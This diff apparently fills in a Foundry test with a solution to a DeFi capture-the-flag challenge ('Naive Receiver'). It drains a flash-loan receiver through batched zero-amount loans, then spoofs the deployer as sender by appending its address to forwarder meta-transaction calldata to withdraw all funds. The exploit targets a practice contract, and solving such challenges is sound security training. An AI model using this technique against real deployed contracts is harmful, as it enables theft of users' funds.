@@ -77,7 +77,54 @@ contract NaiveReceiverChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_naiveReceiver() public checkSolvedByPlayer {
+        bytes[] memory flashLoanCalls = new bytes[](10);
+
+        for ( uint i = 0; i < 10; i++ ) {
+          flashLoanCalls[i] = abi.encodeWithSelector(
+            pool.flashLoan.selector,
+            receiver,
+            address(weth),
+            0,
+            ""
+          );
+        }
+
+        pool.multicall(flashLoanCalls);
+        bytes memory withdrawCalldata = abi.encodePacked(
+          abi.encodeCall(pool.withdraw, ( WETH_IN_POOL + WETH_IN_RECEIVER, payable(player))), deployer
+        );
+
+        bytes[] memory multicallData = new bytes[](1);
+        multicallData[0] = withdrawCalldata;
         
+        bytes memory finalData = abi.encodeWithSelector(
+          pool.multicall.selector,
+          multicallData
+        );
+
+         BasicForwarder.Request memory request = BasicForwarder.Request({
+                from: player,
+                target: address(pool),
+                value: 0,
+                gas: 1000000,
+                nonce: forwarder.nonces(player),
+                data: finalData,
+                deadline: block.timestamp + 1000
+            });
+
+
+            bytes32 digest = keccak256(abi.encodePacked(
+                "\x19\x01",
+                forwarder.domainSeparator(),
+                forwarder.getDataHash(request)
+            ));
+            
+            (uint8 v, bytes32 r, bytes32 s) = vm.sign(playerPk, digest);
+            bytes memory signature = abi.encodePacked(r, s, v);
+            
+            forwarder.execute{value: 0}(request, signature);
+            
+            weth.transfer(recovery, weth.balanceOf(player));
     }
 
     /**
